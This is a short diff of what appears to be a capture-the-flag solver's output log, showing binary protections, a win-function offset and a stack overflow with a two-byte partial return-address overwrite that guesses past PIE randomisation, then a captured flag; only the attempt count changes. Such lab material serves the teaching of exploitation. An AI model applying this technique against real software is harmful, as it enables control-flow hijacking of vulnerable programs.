@@ -1,5 +1,5 @@
     protections: arch=amd64 RELRO=Full canary=False NX=True PIE=True
     win offset: 0x137b
 [*] Write 0x28 bytes of padding, then 2 bytes: (guess << 12) | low 12 bits of win+5, with guess = 0
-    attempts: 34
+    attempts: 3
 [+] FLAG: FLAG{two_bytes_and_some_luck}
